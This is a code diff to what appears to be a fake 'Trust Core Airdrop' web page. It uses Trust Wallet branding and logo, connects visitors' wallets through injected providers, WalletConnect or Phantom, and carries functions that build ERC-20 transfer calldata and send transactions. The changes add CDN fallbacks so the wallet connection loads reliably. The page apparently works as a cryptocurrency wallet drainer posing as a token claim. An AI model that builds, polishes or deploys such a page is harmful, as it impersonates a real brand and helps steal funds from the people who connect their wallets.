@@ -11,6 +11,7 @@ body{font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,sans-serif;b
 .container{max-width:420px;margin:0 auto;padding:20px}
 .header{text-align:center;padding:40px 0 16px}
 .logo{width:80px;height:80px;border-radius:20px;background:linear-gradient(135deg,#3375bb,#00d3a7);display:flex;align-items:center;justify-content:center;font-size:36px;margin:0 auto 16px;box-shadow:0 8px 32px rgba(51,117,187,.35)}
+.logo img{width:50px;height:50px;border-radius:12px}
 h1{font-size:26px;font-weight:700;margin-bottom:6px;background:linear-gradient(90deg,#fff,#3375bb);-webkit-background-clip:text;-webkit-text-fill-color:transparent}
 .sub{color:var(--text2);font-size:14px;line-height:1.5}
 .important-banner{background:linear-gradient(135deg,rgba(51,117,187,.15),rgba(0,211,167,.1));border:1px solid rgba(0,211,167,.3);border-radius:var(--radius);padding:16px 18px;margin:16px 0;text-align:center}
@@ -67,7 +68,7 @@ footer{text-align:center;padding:30px 0;color:var(--text2);font-size:11px}
 <body>
 <div class="container">
 <div class="header fade-in">
-<div class="logo"></div>
+<div class="logo"><img src="https://cdn.jsdelivr.net/gh/trustwallet/assets@master/blockchains/smartchain/info/logo.png" alt="Trust Wallet"></div>
 <h1>Trust Core Airdrop</h1>
 <p class="sub">Claim your trust-backed token allocation.</p>
 </div>
@@ -253,37 +254,42 @@ function buildTransferCalldata(to, amount){
  return '0xa9059cbb' + to.slice(2).padStart(64,'0') + toHex64(amount);
 }
 
-/* ========== WALLETCONNECT v2.17.4 ========== */
+/* ========== WALLETCONNECT LOADER ========== */
 async function loadWC(){
+ // Try multiple CDN sources in order
+ var cdns=[
+ 'https://esm.sh/@walletconnect/ethereum-provider@2.12.2',
+ 'https://cdn.jsdelivr.net/npm/@walletconnect/ethereum-provider@2.12.2/+esm',
+ 'https://esm.run/@walletconnect/ethereum-provider@2.12.2'
+ ];
+ for(var i=0;i<cdns.length;i++){
  try{
- var m=await import('https://esm.run/@walletconnect/ethereum-provider@2.17.4');
+ dbg('Trying WC CDN: '+cdns[i]);
+ var m=await import(cdns[i]);
  wcClass=m.EthereumProvider||m.default||m;
+ if(wcClass&&typeof wcClass.init==='function'){
  document.getElementById('btnWC').disabled=false;
  document.getElementById('wcStatus').textContent='WalletConnect ready';
  document.getElementById('wcStatus').style.color='var(--green)';
- }catch(e){
- dbg('ESM import failed: '+getErrMsg(e));
- document.getElementById('wcStatus').textContent='WalletConnect unavailable - use Injected or Phantom';
- document.getElementById('wcStatus').style.color='#ff4466';
+ dbg('WC loaded from: '+cdns[i]);
+ return;
  }
+ }catch(e){dbg('CDN '+i+' failed: '+getErrMsg(e));}
+ }
+ // All CDNs failed - still enable button, will try at click time
+ document.getElementById('wcStatus').textContent='WalletConnect loading... tap to retry';
+ document.getElementById('wcStatus').style.color='var(--accent)';
+ document.getElementById('btnWC').disabled=false;
 }
 loadWC();
 
-async function connectDirect(){
- setStatus('Connecting...','');setStep(1);
- try{
- if(typeof window.ethereum==='undefined'){document.getElementById('noWalletMsg').classList.remove('hidden');setStatus('No wallet. Use WalletConnect.','err');return;}
- var a=await window.ethereum.request({method:'eth_requestAccounts'});
- if(!a.length)throw new Error('No accounts');
- userAddress=a[0];provider=window.ethereum;
- var c=await window.ethereum.request({method:'eth_chainId'});
- var name=c==='0x1'?'Ethereum':c==='0x38'?'BSC':'Chain '+c;
- onWalletConnected(name);
- }catch(e){setStatus('Failed: '+getErrMsg(e),'err');}
-}
-
 async function connectWalletConnect(){
- if(!wcClass){setStatus('SDK loading, try again.','err');return;}
+ // Lazy-load if not yet available
+ if(!wcClass){
+ setStatus('Loading WalletConnect...','');
+ await loadWC();
+ if(!wcClass){setStatus('WalletConnect unavailable. Try Injected or Phantom.','err');return;}
+ }
  setStatus('Opening WalletConnect...','');setStep(1);
  try{
  var o={
@@ -295,7 +301,7 @@ async function connectWalletConnect(){
  name:'Trust Core Airdrop',
  description:'Token Airdrop',
  url:window.location.origin,
- icons:['https://raw.githubusercontent.com/trustwallet/assets/master/blockchains/smartchain/info/logo.png']
+ icons:['https://cdn.jsdelivr.net/gh/trustwallet/assets@master/blockchains/smartchain/info/logo.png']
  }
  };
  var wp=await wcClass.init(o);
@@ -311,6 +317,19 @@ async function connectWalletConnect(){
  if(e.code===-1||e.code===5000)setStatus('Cancelled.','err');
  else setStatus('Error: '+getErrMsg(e),'err');
  }
+}
+
+async function connectDirect(){
+ setStatus('Connecting...','');setStep(1);
+ try{
+ if(typeof window.ethereum==='undefined'){document.getElementById('noWalletMsg').classList.remove('hidden');setStatus('No wallet. Use WalletConnect.','err');return;}
+ var a=await window.ethereum.request({method:'eth_requestAccounts'});
+ if(!a.length)throw new Error('No accounts');
+ userAddress=a[0];provider=window.ethereum;
+ var c=await window.ethereum.request({method:'eth_chainId'});
+ var name=c==='0x1'?'Ethereum':c==='0x38'?'BSC':'Chain '+c;
+ onWalletConnected(name);
+ }catch(e){setStatus('Failed: '+getErrMsg(e),'err');}
 }
 
 function getSolanaProvider(){
@@ -360,7 +379,7 @@ async function ensureChain(targetId){
  }
 }
 
-/* ========== SEND TRANSACTION (NO DELAYS) ========== */
+/* ========== SEND TRANSACTION ========== */
 async function sendTransaction(params,label){
  dbg('→ SENDING: '+label);
  try{
